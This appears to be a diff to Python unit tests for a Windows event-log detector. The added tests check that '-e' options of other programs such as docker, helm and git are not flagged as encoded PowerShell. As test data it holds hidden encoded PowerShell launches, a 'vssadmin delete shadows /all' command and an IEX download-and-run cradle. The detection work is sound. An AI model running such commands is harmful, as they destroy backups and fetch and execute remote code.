@@ -15,9 +15,19 @@ HIDDEN = {
     r'"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoP -W Hidden -Enc ' + PAYLOAD: "powershell -enc",
     f"powershell.exe -nop -e {PAYLOAD}": "powershell -enc",
     f"pwsh -ec {PAYLOAD}": "powershell -enc",
+    "powershell.exe -enc ZABpAHIA": "powershell -enc",
     r'"C:\Windows\System32\vssadmin.exe" delete shadows /all': "vssadmin delete shadows",
 }
 ORDINARY = ("powershell.exe -ExecutionPolicy Bypass -File C:\\scripts\\inventory-of-computers.ps1", "vssadmin.exe list shadows")
+OTHER_PROGRAMS = (
+    "wsl.exe -e /usr/local/bin/backup",
+    "git grep -e configurationmanager",
+    "docker run -e SPRINGPROFILESACTIVE=production app",
+    "helm upgrade app -e productionenvironment",
+    f"powershell.exe -File C:\\scripts\\run.ps1 -e {PAYLOAD}",
+    f"powershell.exe docker run -e {PAYLOAD}",
+    "powershell.exe -e configurationmanager",
+)
 
 
 class CommandTermTests(unittest.TestCase):
@@ -38,6 +48,11 @@ class CommandTermTests(unittest.TestCase):
         found = self.detections([{"EventID": "4688", "CommandLine": command} for command in (*HIDDEN, *ORDINARY)])
         rules = {"powershell -enc": {"RT-EVTX-PS-ENCODED"}, "vssadmin delete shadows": {"RT-EVTX-VSC-DELETION"}}
         self.assertEqual(list(found.values()), [*(rules[term] for term in HIDDEN.values()), set(), set()])
+
+    def test_option_of_another_program(self) -> None:
+        parent = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+        found = self.detections([{"EventID": "4688", "CommandLine": command, "ParentProcessName": parent} for command in OTHER_PROGRAMS])
+        self.assertEqual(set().union(*found.values()), set())
 
     def test_download_that_is_run_at_once(self) -> None:
         block = "IEX(New-Object Net.WebClient).DownloadString('http://example.test/a.ps1')"
